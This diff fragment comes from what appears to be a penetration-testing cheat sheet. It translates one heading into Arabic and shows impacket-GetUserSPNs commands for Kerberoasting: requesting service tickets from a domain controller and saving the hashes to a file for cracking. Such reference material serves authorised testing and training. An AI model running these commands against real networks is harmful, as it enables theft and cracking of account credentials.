@@ -12,7 +12,7 @@ finds and requests Kerberos service tickets for user accounts with SPNs
 
 ```impacket-GetUserSPNs [domain]/[user]:[password] -dc-ip [dc-ip] -request```
 
-**Output to file for cracking**
+**الإخراج إلى ملف لتكسير**
 
 ```impacket-GetUserSPNs [domain]/[user]:[password] -dc-ip [dc-ip] -request -outputfile [hashes.txt]```
 
